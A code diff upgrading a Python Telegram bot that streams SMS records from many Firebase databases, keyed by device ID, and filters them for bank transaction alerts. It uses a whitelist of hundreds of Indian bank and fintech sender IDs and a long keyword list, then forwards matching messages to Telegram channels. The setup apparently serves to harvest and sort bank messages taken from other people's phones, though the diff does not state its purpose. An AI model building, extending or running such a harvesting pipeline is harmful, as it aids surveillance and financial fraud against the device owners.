@@ -1,14 +1,14 @@
 """
 ╔══════════════════════════════════════════════╗
-║   PREMIUM AUTO TOKEN BOT  v3.6 (FINAL)       ║
-║   SSE Streaming · Multi-Firebase · Bank Only ║
+║   PREMIUM AUTO TOKEN BOT  v3.9 (FINAL)       ║
+║   SSE · Bank Filter · Debug · Stats · Admin  ║
 ║   Owner: 7949539794  |  Admin: 8897775081    ║
 ╚══════════════════════════════════════════════╝
 pip install aiogram==3.17.0 aiohttp>=3.10.0 uvloop orjson
 python bot.py
 """
 
-import asyncio, json, os, time, logging, re, html
+import asyncio, json, os, time, logging, re, html, glob
 from datetime import datetime
 from copy import deepcopy
 
@@ -16,7 +16,8 @@ import aiohttp
 from aiohttp import web
 from aiogram import Bot, Dispatcher, F, Router
 from aiogram.types import (
-    Message, ReplyKeyboardMarkup, KeyboardButton,
+    Message, CallbackQuery, ReplyKeyboardMarkup, KeyboardButton,
+    InlineKeyboardMarkup, InlineKeyboardButton, FSInputFile,
 )
 from aiogram.filters import Command
 from aiogram.fsm.context import FSMContext
@@ -79,110 +80,503 @@ def e(eid, fallback="🔥"):
     return f'<tg-emoji emoji-id="{eid}">{fallback}</tg-emoji>'
 
 # ══════════════════════════════════════════════
-#  BANK SENDER WHITELIST
+#  MEGA BANK SENDER WHITELIST (500+)
 # ══════════════════════════════════════════════
 BANK_SENDERS = {
-    # SBI
-    "SBIBNK", "SBIPSG", "SBIINB", "SBINNN",
-    # HDFC
-    "HDFCBK", "HDFCBN",
-    # ICICI
-    "ICICIB", "ICICIBK", "ICICIT",
-    # Axis
-    "AXISBK", "AXIS",
-    # Kotak
-    "KOTAKB",
-    # PNB
-    "PNBSMS", "PNBBNK",
-    # BoB
-    "BOBTXN", "BOBMSG", "BARBSM",
-    # Canara
-    "CANBNK", "CNRBNK",
-    # Indian Bank
-    "INDBNK", "INDBKS",
-    # UCO
-    "UCOBNK",
-    # IOB
-    "IABORB", "IOBSMS",
-    # Yes Bank
-    "YESBNK", "YESBK",
-    # IDFC First
-    "IDFCFB", "IDFCBK",
-    # Federal
-    "FDRLBN", "FEDBK",
-    # IndusInd
-    "INDUSB",
-    # Jana SFB
-    "JANABN",
-    # Paytm
-    "PAYTM",
-    # BoI
-    "ABORBI", "BOISML",
-    # DBS
-    "DBSBNK",
-    # Union Bank
-    "UBISMS",
-    # Central Bank
-    "CENTBK",
-    # South Indian Bank
-    "SIBANK",
-    # Karnataka Bank
-    "KTKBNK",
-    # Airtel Payments
-    "AIRBNK",
-    # Jio Payments
-    "JIOBKS",
-    # IPPB
-    "IPPBNK",
-    # OneCard
-    "ONECRD",
-    # Slice
-    "SLICEP",
-    # LazyPay
-    "LAZPAY",
-    # Jupiter
-    "JUPBNK",
-    # CRED
-    "CREDCP",
-    # Juspay
-    "JUSBNK",
-    # AU SFB
-    "AUBANK", "AUBL",
-    # Ujjivan
-    "UJJIVAN",
-    # Equitas
-    "EQUITAS",
-    # Suryoday
-    "SURYODAY",
-    # Utkarsh
-    "UTKARSH",
-    # ESAF
-    "ESAF",
-    # Capital SFB
-    "CAPITAL",
-    # Bhim
-    "BHIMAP",
+    # PUBLIC SECTOR
+    "SBIBNK", "SBIPSG", "SBIINB", "SBINNN", "SBINOT", "SBIOTP",
+    "SBICRD", "SBIOLA", "MYSBIC", "SBICGV", "GOSBIC", "SBICHR",
+    "SBIUPI", "SBISMS", "SBIALR", "SBITXN",
+    "PNBSMS", "PNBBNK", "PNBOTP", "PNBUPI", "PNBTXN", "PNBALR",
+    "BOBTXN", "BOBMSG", "BARBSM", "BOBOTP", "BOBTRE", "BOBCRD",
+    "BOBFSL", "BOBSCF", "BOBCRM", "BOBBIZ", "BOBUPI", "BOBCMS",
+    "BOBFRM", "BOBALR", "BOBSMS",
+    "CANBNK", "CNRBNK", "CANOTP", "CANUPI", "CANTXN", "CANALR",
+    "INDBNK", "INDBKS", "INDOTP", "INDUPI", "INDTXN", "INDALR",
+    "UCOBNK", "UCOOTP", "UCOUPI", "UCOTXN", "UCOALR",
+    "IABORB", "IOBSMS", "IOBOTP", "IOBUPI", "IOBTXN", "IOBALR",
+    "ABORBI", "BOISML", "BOIINT", "BOINJG", "BOIVKG", "BOIJGB",
+    "BOIOTP", "BOIUPI", "BOITXN", "BOIALR",
+    "UNIONB", "UBISMS", "UNIONOTP", "UNIONUPI", "UNIONTXN", "UNIONALR",
+    "CENTBK", "CENTOTP", "CENTUPI", "CENTTXN", "CENTALR",
+    "IDBIBK", "IDBI", "IDBIOTP", "IDBIUPI", "IDBITXN", "IDBIALR",
+    "PSBSMS", "PSBBNK", "PSBOTP", "PSBUPI", "PSBTXN",
+    "MAHB", "MAHBSMS", "MAHBOTP", "MAHBUPI", "MAHBTXN",
+    # PRIVATE
+    "HDFCBK", "HDFCBN", "HDFCOTP", "HDFCUPI", "HDFCTXN", "HDFCALR",
+    "HDFCMF", "HDFCLI", "HDFCCR", "HDFCFS",
+    "ICICIB", "ICICIBK", "ICICIT", "ICICIOTP", "ICICIUPI", "ICICITXN",
+    "ICICIALR", "ICICICR", "ICICIMU", "ICICIPR",
+    "AXISBK", "AXIS", "AXISOTP", "AXISUPI", "AXISTXN", "AXISALR",
+    "AXISCR", "AXISMF",
+    "KOTAKB", "KOTAKS", "KOTAKOTP", "KOTAKUPI", "KOTAKTXN", "KOTAKALR",
+    "KOTAKCR", "KOTAKMF",
+    "YESBNK", "YESBK", "YESOTP", "YESUPI", "YESTXN", "YESALR",
+    "IDFCFB", "IDFCBK", "IDFCTS", "IDFSIT", "IDFCOTP", "IDFCUPI",
+    "IDFCTXN", "IDFCALR", "IDFCMF",
+    "FDRLBN", "FEDBK", "FEDOTP", "FEDUPI", "FEDTXN", "FEDALR",
+    "INDUSB", "INDB", "INDUSOTP", "INDUSUPI", "INDUSALR",
+    "JANABN", "JANAOTP", "JANAUPI", "JANATXN",
+    "RBLBNK", "RBLOTP", "RBLUPI", "RBLTXN",
+    "DLXB", "DHANLAXMI", "DLXBOTP",
+    "KVBL", "KVBOTP", "KVBUPI", "KVBTXN",
+    "SIBANK", "SIBSMS", "SIBOTP", "SIBUPI", "SIBTXN",
+    "KTKBNK", "KARB", "KTKOTP", "KTKUPI", "KTKTXN",
+    "CIUB", "CIUBOTP", "CIUBUPI", "CIUBTXN",
+    "CSBK", "CSBOTP", "CSBUPI",
+    "CSBBNK", "CSBALR",
+    "NTBL", "NAINITAL",
+    "DBSBNK", "DBSOTP", "DBSUPI",
+    "BANDHN", "BANDHAN", "BANDOTP", "BANDUPI",
+    "DCBANK", "DCBBNK", "DCBOTP", "DCBUPI", "DCBTXN",
+    "CITIBK", "CITIOTP", "CITIUPI",
+    "HSBCIN", "HSBCOTP", "HSBCUPI",
+    "SCBANK", "SCBOTP", "SCBUPI",
+    "DBOTP", "DBUPI",
+    "BARCLY", "BARCLAYS",
+    # SMALL FINANCE
+    "AUBANK", "AUBL", "AUOTP", "AUUPI", "AUTXN",
+    "UJJIVAN", "UJJIVN", "UJJOTP", "UJJUPI",
+    "EQUITAS", "EQOTP", "EQUPI",
+    "SURYODAY", "SSFBNK", "SRYLTD", "SURYAOTP", "SURYAUPI",
+    "UTKARSH", "UTKOTP", "UTKUPI",
+    "ESAF", "ESAFOTP", "ESAFUPI",
+    "CAPITAL", "CAPSFB", "CAPOTP", "CAPUPI",
+    "FINCARE", "FINCAR", "FINOTP",
+    "FSFB", "FSFBANK",
+    # PAYMENT BANKS
+    "PAYTM", "PAYTMB", "PAYTMOTP", "PAYTMUPI",
+    "AIRBNK", "AIRPOTP", "AIRUPI",
+    "JIOBKS", "JIOOTP", "JIOUPI",
+    "IPPBNK", "IPPBOTP", "IPPBUPI",
+    "NSDLPB", "NSDLOTP",
+    "FINOPB", "FINO", "FINOOTP",
+    "ADITYAPB", "APBOTP",
+    # WALLETS / FINTECH
+    "ONECRD", "SLICEP", "LAZPAY", "JUPBNK", "CREDCP", "JUSBNK",
+    "BHIMAP", "BHIM", "BHIMOTP",
+    "PHONEPE", "PHONEP", "PPEOTP",
+    "GPAY", "GOOGLEPAY", "GPAYOTP",
+    "AMZPAY", "AMAZONPAY", "AMZOTP",
+    "MOBIKWIK", "MOBIK", "MOBIOTP",
+    "FREECHARGE", "FREECH", "FCOTP",
+    "RAZORPAY", "RAZOR", "RZPOTP",
+    "PAYU", "PAYUOTP",
+    "CCAVENUE", "CCAOTP",
+    "BILLDESK", "BILLOTP",
+    "CASHFREE", "CSHFRE", "CFOTP",
+    "OLAMONEY", "OLAOTP",
+    "UBERPAY", "UBEROTP",
+    "SIMPLE", "SIMPLEOTP",
+    "CRED", "CREDOTP",
+    "POPCLUB", "POPOTP",
+    "DREAMPLUG", "DREAMOTP",
+    "MONEYVIEW", "MONEYOTP",
+    # NBFCs
+    "BAJAJF", "BAJAJ", "BAJOTP", "BAJFIN",
+    "CHOFIN", "CHOLA", "CHOLOTP",
+    "MUTHUT", "MUTFIN", "MUTHOTP", "MUTMOTP",
+    "MCSLTD", "MCSOTP",
+    "HDBFSL", "HDBOTP",
+    "SATINC", "SATIN", "SATOTP",
+    "CREDLA", "CREDILA", "CREDOTP",
+    "MHOFIN", "MANAPPURAM", "MANOTP",
+    "HEROFI", "HEROFC", "HEROOTP",
+    "MMTRIP", "MMTOTP",
+    "ABCINV", "ABCMONEY", "ABCOTP",
+    "KOTAKS", "KOTSEC", "KSOTP",
+    "BAJAJFS", "BAJFS", "BAJALR",
+    "TATACAP", "TATCAP", "TATOTP",
+    "SHRIRAM", "SHRIFIN", "SHRMOTP",
+    "LNTFIN", "LNTF", "LNTOTP",
+    "PNBHFL", "PNBH", "PNBHOTP",
+    "LICHFL", "LICHF", "LICOTP",
+    "HDFCHFL", "HDFCH", "HDFOTP",
+    "ICICIHFL", "ICICIH", "ICIHOTP",
+    "SBINBFC", "SBIHFC", "SBFOTP",
+    "PIRAMAL", "PIRM", "PIRMOTP",
+    "ADITYA", "ABCL", "ABCLOTP",
+    "TATA", "TATAC", "TATOTP",
+    "MAHINDRA", "MAHIND", "MAHOTP",
+    "TRACTOR", "TMF", "TMFOTP",
+    "UGRO", "UGROOTP",
+    "CAPRIF", "CAPRI", "CAPROTP",
+    "INCRED", "INCREDOTP",
+    "LENDINGK", "LENDOTP",
+    "OFBUSINESS", "OFB", "OFBOTP",
+    "INDIASHL", "ISHL", "ISHLOTP",
+    "RELIANCE", "RCL", "RCLOTP",
+    "BAJAJHFL", "BAJHL", "BHLOTP",
+    "INDOSTAR", "INDOST", "INDOTP",
+    "PIRAMALH", "PIRHFL", "PIRHOTP",
+    "ADANIF", "ADANIF", "ADNFOTP",
+    "JIOFIN", "JIOF", "JIOFOTP",
+    # INSURANCE
+    "LICIND", "LIC", "LICOTP", "LICPRM",
+    "UIICHO", "UIIC", "UIICOTP",
+    "HDFCLI", "HDFCL", "HLIOTP",
+    "ICICIPR", "ICICIP", "IPRUOTP",
+    "SBILIFE", "SBIL", "SBLOTP",
+    "MAXLIFE", "MAXL", "MAXLOTP",
+    "BAJAJAL", "BAJAJALL", "BALOTP",
+    "TATAAIA", "TATAAI", "TAAOTP",
+    "KOTAKLF", "KOTL", "KLFOTP",
+    "BIRLA", "BIRLASL", "BSLOTP",
+    "ADITYAB", "ABSLI", "ABSLOTP",
+    "MHDIGI", "MAGMA", "MAGOTP",
+    "MAXBUP", "NIVAB", "NIVOTP",
+    "STARHL", "STARH", "STAROTP",
+    "NIVA", "NIVABUPA", "NIVBOTP",
+    "RELIANCEG", "RGL", "RGLOTP",
+    "AVIVA", "AVIVAOTP",
+    "DHFL", "DHFLOTP",
+    # MUTUAL FUNDS
+    "HDFCMF", "HDFCMFOTP",
+    "NAVIMF", "NAVI", "NAVOTP",
+    "DSPAMC", "DSP", "DSPOTP",
+    "ICICIMF", "ICICIM", "IMFOTP",
+    "SBIMF", "SBIM",
+    "AXISMF", "AXISM", "AMFOTP",
+    "KOTAKMF", "KOTM", "KMFOTP",
+    "NIPPON", "NIPP", "NIPOTP",
+    "FRANKLIN", "FRANK", "FRKOTP",
+    "UTIMF", "UTI", "UTIOTP",
+    "TATAMF", "TATAM", "TMFOTP",
+    "ADITYABSL", "ABSL", "ABSLMF",
+    "MIRAE", "MIRAEOTP",
+    "MOTILAL", "MOSL", "MOSLOTP",
+    "EDELWEISS", "EDEL", "EDELOTP",
+    "PPFAS", "PPFASOTP",
+    "ZERODHA", "ZEROD", "ZEROTP",
+    "GROWW", "GROWWOTP",
+    "UPSTOX", "UPSTX", "UPXOTP",
+    "ANGEL", "ANGELOTP",
+    "5PAISA", "5PAISAOTP",
+    "IIFL", "IIFLOTP",
+    # CREDIT CARDS
+    "SBICRD", "SBICGV", "SBICHR", "SBICARD",
+    "HDFCCR", "HDFCCRD",
+    "ICICICR", "ICICICRD",
+    "AXISCR", "AXISCRD",
+    "KOTAKCR", "KOTAKCRD",
+    "YESCR", "YESCRD",
+    "IDFCCR", "IDFCCRD",
+    "AMEX", "AMEXOTP",
+    "CITICR",
+    "SCBCR",
+    "RBLCR",
+    "FEDCR",
+    "BOBCRD", "BOBFSL",
+    # CO-OPERATIVE BANKS
+    "SRCB", "BCBM", "TJSB", "TJSBNK", "TJSBIB", "TJSBPM", "TJSBSB",
+    "COSMOS", "COSMOSB", "NKGSBK", "MSBLPN", "SDCCBK", "BCUBHO",
+    "BMBL", "KDIX", "SVCX", "SVSX", "SULX", "SUNB", "SUMX",
+    "SUTB", "SSLX", "UNSX", "BNBX", "BNCX", "BNSX",
+    "BSBX", "BKCX", "BJUX", "BKXS", "BKDN", "BKID",
+    "ABHY", "AMDN", "AJHC", "ALMORA", "AUCB",
+    "BARB", "BGBX", "BMSX",
+    "DCB", "DCBBNK", "DCBANK",
+    "JANABN", "JANA", "JANOTP",
+    "KARB", "KTKBNK", "KVB", "KVBL",
+    "NKB", "NKGSB", "NKBOTP",
+    "PATS", "PATAN", "PATANB",
+    "RSCB", "RSCBOTP",
+    "SIBL", "SIBANK", "SIBOTP",
+    "SMCBLT", "SMCBL", "SMCBOTP",
+    "SDCCBK", "SINDHUDURG", "SDCCOTP",
+    "TJSB", "TJSBNK", "TJSBOTP",
+    "VARA", "VARACHHA", "VARAOTP",
+    "VASB", "VASAI", "VASAOTP",
+    "VSB", "VIJAYA", "VSBOTP",
+    "YAVATMAL", "YAV", "YAVOTP",
+    "ZILA", "ZILAOTP",
+    "ABHYUDAYA", "ABHY", "ABHYOTP",
+    "AHMEDNAGAR", "AMDN", "AMDNB",
+    "AKOLA", "AKOLAOTP",
+    "AMRAVATI", "AMR", "AMROTP",
+    "ANDHRA", "ANDHRAB", "ANDBOTP",
+    "APNA", "APNAB", "APNAOTP",
+    "BARODA", "BARB", "BARBOTP",
+    "BHAGINI", "BNSX", "BNSOTP",
+    "BHANDARI", "BHAND", "BHANDOTP",
+    "BHARAT", "BCBM", "BCBMOTP",
+    "BIJNOR", "BJUX", "BJUXOTP",
+    "BETUL", "BNBX", "BNBXOTP",
+    "CHITNAVISPURA", "CHIT", "CHITOTP",
+    "CITIZEN", "CITIZ", "CITZOTP",
+    "DEOGIRI", "DEOG", "DEOGOTP",
+    "DOMBIVLI", "DOMB", "DOMBOTP",
+    "GANESH", "GANESHOTP",
+    "GOKAK", "GOKAKOTP",
+    "HIMACHAL", "HPSCB", "HPSOTP",
+    "IDUKKI", "IDUK", "IDUKOTP",
+    "INDORE", "INDOREOTP",
+    "JALGAON", "JALG", "JALGOTP",
+    "JAMMU", "JKBANK", "JKOTP",
+    "JANATA", "JANATAOTP",
+    "KALYAN", "KALY", "KALYOTP",
+    "KANARA", "KANARAOTP",
+    "KARAD", "KARADOTP",
+    "KARNATAKA", "KARB", "KARBOTP",
+    "KERALA", "KERALAOTP",
+    "KOLHAPUR", "KOLH", "KOLHOTP",
+    "KOTA", "KOTAOTP",
+    "LATUR", "LATUROTP",
+    "MADHAV", "MADH", "MADHOTP",
+    "MAHESH", "MSBLPN", "MSBLOTP",
+    "MALKAPUR", "MALK", "MALKOTP",
+    "MANDVI", "MANDV", "MANDOTP",
+    "MANJRA", "MANJ", "MANJOTP",
+    "MEHSANA", "MEHS", "MEHSOTP",
+    "MOTIRAM", "MOTI", "MOTIOTP",
+    "NAGARIK", "NAGAR", "NAGOTP",
+    "NAGPUR", "NAGP", "NAGPOTP",
+    "NANDED", "NAND", "NANDOTP",
+    "NASHIK", "NASH", "NASHOTP",
+    "NILKANTH", "NILK", "NILKOTP",
+    "NIRMAL", "NIRM", "NIRMOTP",
+    "NUTAN", "NUTANOTP",
+    "PANDHARPUR", "PAND", "PANDOTP",
+    "PARBHANI", "PARB", "PARBOTP",
+    "PIMPRI", "PIMP", "PIMPOTP",
+    "PUNE", "PUNEOTP",
+    "RAJKOT", "RAJK", "RAJKOTP",
+    "RATNAGIRI", "RATN", "RATNOTP",
+    "SANGAMNER", "SANG", "SANGOTP",
+    "SANGLI", "SANGL", "SANGLOTP",
+    "SATARA", "SATARAOTP",
+    "SHIVAJI", "SHIV", "SHIVOTP",
+    "SHREE", "SHREEOTP",
+    "SOLAPUR", "SOLA", "SOLAOTP",
+    "SURAT", "SURATOTP",
+    "THANE", "THANEOTP",
+    "TIRUPATI", "TIRU", "TIRUOTP",
+    "UDGIR", "UDGIOTP",
+    "UNA", "UNAOTP",
+    "VARDHMAN", "VARDH", "VARDOTP",
+    "VIJAY", "VIJAYOTP",
+    "VISHWAS", "VISH", "VISHOTP",
+    "WARDHA", "WARDHAOTP",
+    # RRBs
+    "BGBX", "BGBOTP", "BGBUPI",
+    "BARODAUP", "BARUPOTP",
+    "KGB", "KGBOTP", "KGBUPI",
+    "JRGB", "JRGBOTP",
+    "MPGB", "MPGBOTP",
+    "APGB", "APGBOTP",
+    "TSGB", "TSGBOTP",
+    "JHGB", "JHGBOTP",
+    "UKGB", "UKGBOTP",
+    "HPGB", "HPGBOTP",
+    "PBGB", "PBGBOTP",
+    "HGB", "HGBOTP",
+    "UPGB", "UPGBOTP",
+    "BRGB", "BRGBOTP",
+    "WBGB", "WBGBOTP",
+    "ORGB", "ORGBOTP",
+    "ASGB", "ASGBOTP",
+    "MEGB", "MEGBOTP",
+    "NAGB", "NAGBOTP",
+    "MIZGB", "MIZGBOTP",
+    "TRGB", "TRGBOTP",
+    "SKGB", "SKGBOTP",
+    "JKGB", "JKGBOTP",
+    "CGGB", "CGGBOTP",
+    "GGB", "GGBOTP",
+    "JGB", "JGBOTP",
+    "SGB", "SGBOTP",
+    "VGB", "VGBOTP",
+    "DGB", "DGBOTP",
+    # OTHER FINANCIAL
+    "NPCI", "NPCIOTP", "NPCIUPI",
+    "UPI", "UPIOTP", "UPITXN",
+    "IMPS", "IMPSOTP", "IMPSTXN",
+    "NEFT", "NEFTOTP", "NEFTTXN",
+    "RTGS", "RTGSOTP", "RTGSTXN",
+    "BHARATQR", "BHARATBILL",
+    "AEPS", "AEPSOTP",
+    "RUPAY", "RUPAYOTP",
+    "VISA", "VISAOTP",
+    "MASTERCARD", "MASTERCARDOTP",
+    "MAESTRO", "MAESTROOTP",
+    "NFS", "NFSOTP",
+    "EPFO", "EPFOOTP",
+    "PPF", "PPFOTP",
+    "NPS", "NPSOTP",
+    "GSTN", "GSTNOTP",
+    "TRACES", "TRACESOTP",
+    "CDSL", "CDSLOTP",
+    "CAMS", "CAMSOTP",
+    "KARVY", "KARVYOTP",
+    "KFINTECH", "KFINOTP",
+    "LINKDIN", "LINKDINOTP",
 }
 
 # ══════════════════════════════════════════════
-#  STRONG BANK KEYWORDS (sirf transaction-specific)
+#  MEGA BANK KEYWORDS (list-based — 300+)
 # ══════════════════════════════════════════════
-BANK_KW = re.compile(
-    r"(?:debited|credited|withdrawn|deposited|"
-    r"a/c|acct|account|"
-    r"txn|transaction|"
-    r"upi|imps|neft|rtgs|"
-    r"available balance|avail bal|"
-    r"spent|received|"
-    r"balance is|bal is|bal\.?\s?rs)",
-    re.I,
-)
+BANK_KEYWORDS = [
+    # DEBIT / CREDIT
+    "debited", "debit", "credited", "credit", "deducted", "deduction",
+    "withdrawn", "withdraw", "withdrawal", "deposited", "deposit",
+    "charged", "charge", "charges", "fee", "fees", "penalty",
+    "spent", "spend", "expense", "expenditure", "paid", "pay", "payment",
+    "received", "receive", "transferred", "transfer", "send", "sent",
+    "refund", "reversal", "reversed", "reverted",
+    "purchase", "bought", "shopping",
+    # ACCOUNT / BALANCE
+    "a/c", "acct", "account", "account no", "acc no",
+    "balance", "bal", "avail bal", "available bal",
+    "available balance", "closing balance", "opening balance",
+    "ledger balance", "current balance",
+    "balance is", "bal is", "bal rs", "bal. rs",
+    # TRANSACTION
+    "txn", "transaction", "trans", "transact",
+    "txn id", "txn no", "transaction id", "transaction no",
+    "ref no", "reference no", "ref. no",
+    "utr", "utr no", "rrn",
+    # PAYMENT METHODS
+    "upi", "imps", "neft", "rtgs",
+    "upi id", "upi ref", "upi txn",
+    "imps ref", "neft ref", "rtgs ref",
+    "wallet", "wallet txn",
+    # CARD
+    "card", "debit card", "credit card", "atm card",
+    "card no", "card ending", "card xx",
+    "atm", "atm txn", "atm withdrawal",
+    "pos", "pos txn", "pos purchase",
+    "ecom", "e-commerce", "online txn",
+    # BANK NAMES
+    "sbi", "state bank", "hdfc", "icici", "axis", "kotak",
+    "pnb", "punjab national", "bob", "bank of baroda",
+    "canara", "indian bank", "uco", "iob", "indian overseas",
+    "yes bank", "idfc", "federal", "indusind",
+    "jana", "paytm", "airtel", "jio",
+    "au bank", "ujjivan", "equitas", "suryoday", "utkarsh", "esaf",
+    # NOTIFICATION
+    "alert", "notification", "info", "information", "update",
+    "confirm", "confirmation", "successful", "success",
+    "approved", "approval", "declined", "failed",
+    "processed", "completed", "complete",
+    "pending", "rejected",
+    # AMOUNT / CURRENCY
+    "rs", "inr", "₹", "amount", "amt",
+    # UPI / APP
+    "gpay", "google pay", "phonepe", "bhim",
+    "amazon pay", "mobikwik", "freecharge",
+    "razorpay", "payu", "ccavenue", "billdesk",
+    # SPECIFIC
+    "emi", "loan", "interest",
+    "salary", "pension",
+    "dividend", "cheque", "chq", "draft", "dd",
+    "fd", "fixed deposit", "rd", "recurring deposit",
+    # MISC
+    "reward", "points", "cashback",
+    "bill", "bill pay", "bill payment",
+    "recharge", "recharged",
+    "prepaid", "postpaid",
+    "insurance", "premium",
+    "tax", "gst", "tds",
+    "toll", "fastag",
+    "metro", "bus", "cab", "fuel",
+    "electricity", "water", "gas", "broadband",
+    # HINDI
+    "जमा", "निकासी", "खाता", "शेष", "राशि",
+    "लेनदेन", "भुगतान", "प्राप्त", "व्यय",
+    "बैलेंस", "क्रेडिट", "डेबिट",
+    # VERBS
+    "has been", "have been",
+    "successfully", "failed to",
+    "from a/c", "to a/c", "from ac", "to ac",
+    "from account", "to account",
+    "debited from", "credited to",
+    "transferred to", "transferred from",
+    "paid to", "paid from", "received from",
+    "sent to", "sent from",
+    "charged to", "charged from",
+    # REF / ID
+    "ref", "reference", "ref id",
+    "txn ref", "transaction ref",
+    "order id", "order no",
+    "invoice", "invoice no",
+    "receipt", "receipt no",
+    # STATUS
+    "status", "updated",
+    "has been credited", "has been debited",
+    "has been processed", "has been approved",
+    "has been declined", "has been failed",
+    "successfully credited", "successfully debited",
+    "successfully processed", "successfully paid",
+    "successfully transferred", "successfully received",
+    # ACCOUNT SPECIFIC
+    "account number",
+    "a/c no", "a/c number",
+    "ending with", "ending in",
+    # UPI SPECIFIC
+    "upi transaction", "upi ref no", "upi ref id",
+    "vpa", "@upi", "@ybl", "@paytm",
+    "@okaxis", "@oksbi", "@okhdfcbank", "@okicici",
+    # NEFT / IMPS / RTGS
+    "neft txn", "neft ref", "neft transaction",
+    "imps txn", "imps ref", "imps transaction",
+    "rtgs txn", "rtgs ref", "rtgs transaction",
+    # ATM / POS
+    "atm cash", "pos payment", "ecom purchase",
+    "online purchase",
+    # EMI / LOAN
+    "emi debit", "emi credit", "emi payment",
+    "loan emi", "loan payment",
+    "loan disbursal", "loan disbursed",
+    "loan approved", "loan rejected",
+    # BILL / PAYMENT
+    "bill paid", "bill generated", "bill amount",
+    "prepaid recharge", "postpaid bill",
+    # FD / RD
+    "fd created", "fd maturity",
+    "rd installment",
+    # CHEQUE / DRAFT
+    "chq no", "dd no", "cleared", "clearing",
+    # INTEREST / DIVIDEND
+    "interest credit", "interest paid", "interest earned",
+    "dividend credit",
+    # SALARY / PENSION
+    "salary credit", "salary credited",
+    "pension credit", "pension credited",
+    # TAX / GST
+    "tax payment", "gst payment", "tds deducted",
+    # TOLL / FASTAG
+    "toll payment", "toll txn",
+    "fastag recharge", "fastag txn",
+    # INSURANCE
+    "insurance premium", "insurance payment",
+    "premium paid", "premium debited",
+    # REWARD / POINTS
+    "reward points", "reward credited",
+    "points credited", "points redeemed",
+    "cashback credited", "cashback received",
+    # INDIAN SPECIFIC
+    "rupay", "visa", "mastercard", "maestro",
+    "npci", "nfs", "aeps",
+    "bharat billpay", "bharat qr",
+]
+
+def _is_word_chars(s):
+    return all(c.isalnum() or c == '_' for c in s)
+
+_parts = []
+for _k in BANK_KEYWORDS:
+    _esc = re.escape(_k)
+    if _is_word_chars(_k):
+        _parts.append(rf'\b{_esc}\b')
+    else:
+        _parts.append(_esc)
+BANK_KW = re.compile(r'(?:' + '|'.join(_parts) + r')', re.I)
 
 # ══════════════════════════════════════════════
 #  OTP / PROMO / SCAM REJECT
 # ══════════════════════════════════════════════
 REJECT_KW = re.compile(
-    r"(?:otp|one.?time|verification code|promo|cashback|offer|discount|"
+    r"(?:otp|one.?time|verification code|promo|cashback offer|offer|discount|"
     r"login|new login|shipped|delivered|order|bill due|statement|"
     r"congratulations|prize|free|win|claim|"
     r"challan|e.?challan|vehicle|rto|morTH|paynow|traffic|violation|"
@@ -193,7 +587,6 @@ REJECT_KW = re.compile(
 )
 
 def extract_sender_id(frm: str) -> str:
-    """AD-HDFCBK-S → HDFCBK, VM-SBIINB-T → SBIINB"""
     f = (frm or "").upper().strip()
     if "-" in f:
         parts = f.split("-")
@@ -202,25 +595,20 @@ def extract_sender_id(frm: str) -> str:
         f = parts[-1] if parts else f
     return f.strip()
 
-def is_bank_sms(frm: str, body: str) -> bool:
+def is_bank_sms(frm: str, body: str):
     if not body:
-        return False
+        return False, "empty body"
     sender = extract_sender_id(frm)
     body_l = body.lower()
-
-    # 1. OTP / promo / scam reject (PEHLE)
-    if REJECT_KW.search(body_l):
-        return False
-
-    # 2. Sender whitelist → BANK ✅ (primary)
-    if sender in BANK_SENDERS:
-        return True
-
-    # 3. Fallback: body me strong bank keyword (sender empty/unknown ho to bhi)
-    if BANK_KW.search(body):
-        return True
-
-    return False
+    m = REJECT_KW.search(body_l)
+    if m:
+        return False, f"reject: {m.group(0)}"
+    if sender and sender in BANK_SENDERS:
+        return True, f"sender: {sender}"
+    m = BANK_KW.search(body)
+    if m:
+        return True, f"body: {m.group(0)}"
+    return False, "no match"
 
 # ══════════════════════════════════════════════
 #  STORAGE
@@ -281,21 +669,26 @@ def usr(uid, d):
         d["users"][k] = {
             "firebases": [], "channels": [],
             "seen_msgs": {}, "username": "",
+            "debug": False,
+            "stats": {"sent": 0, "rejected": 0, "today": 0, "date": ""},
         }
     u = d["users"][k]
     u.setdefault("firebases", [])
     u.setdefault("channels", [])
     u.setdefault("seen_msgs", {})
     u.setdefault("username", "")
+    u.setdefault("debug", False)
+    u.setdefault("stats", {"sent": 0, "rejected": 0, "today": 0, "date": ""})
     return u
 
 def is_admin(uid, d):
     return uid in ADMINS or uid in d.get("admins", [])
 
 # ══════════════════════════════════════════════
-#  SESSION
+#  SESSION + ERROR REPORT
 # ══════════════════════════════════════════════
 _session = None
+_error_rate = {}
 
 def get_session():
     global _session
@@ -304,6 +697,23 @@ def get_session():
             connector=aiohttp.TCPConnector(limit=0, ttl_dns_cache=300)
         )
     return _session
+
+async def report_error(bot, key, msg_text):
+    now = time.time()
+    if now - _error_rate.get(key, 0) < 300:
+        return
+    _error_rate[key] = now
+    try:
+        await bot.send_message(
+            OWNER_ID,
+            f"⚠️ <b>ERROR</b>\n"
+            "━━━━━━━━━━━━━━━━━━━\n"
+            f"🔑 <b>Key</b> : <code>{html.escape(key[:60])}</code>\n"
+            f"📝 <b>Msg</b> : <code>{html.escape(msg_text[:300])}</code>",
+            parse_mode="HTML",
+        )
+    except Exception:
+        pass
 
 def norm_fb(url):
     u = url.strip().rstrip("/")
@@ -351,7 +761,7 @@ async def fb_stream_worker(bot, uid, fb_url, session):
                 timeout=aiohttp.ClientTimeout(total=None, sock_read=None, sock_connect=15),
             ) as resp:
                 if resp.status != 200:
-                    log.warning(f"[SSE] {fb_url} status={resp.status}")
+                    await report_error(bot, f"sse_status:{fb_url}", f"status={resp.status}")
                     await asyncio.sleep(backoff)
                     backoff = min(backoff * 2, 60)
                     continue
@@ -368,10 +778,9 @@ async def fb_stream_worker(bot, uid, fb_url, session):
                         chunk, buf = buf.split("\n\n", 1)
                         await handle_sse_chunk(bot, uid, fb_url, chunk)
         except asyncio.CancelledError:
-            log.info(f"[SSE] stopped {fb_url}")
             return
         except Exception as ex:
-            log.warning(f"[SSE] {fb_url} err: {type(ex).__name__} retry {backoff}s")
+            await report_error(bot, f"sse_err:{fb_url}", f"{type(ex).__name__}: {ex}")
             await asyncio.sleep(backoff)
             backoff = min(backoff * 2, 60)
 
@@ -403,7 +812,6 @@ async def process_message_event(bot, uid, fb_url, path, data):
     u = usr(uid, d)
     if not u["channels"]:
         return
-
     parts = [p for p in path.split("/") if p]
     dev_id = "unknown"
     store = "msg"
@@ -417,18 +825,20 @@ async def process_message_event(bot, uid, fb_url, path, data):
         dev_id = parts[0]
         if len(parts) > 1:
             store = parts[1]
-
     seen_key = f"{dev_id}:{store}"
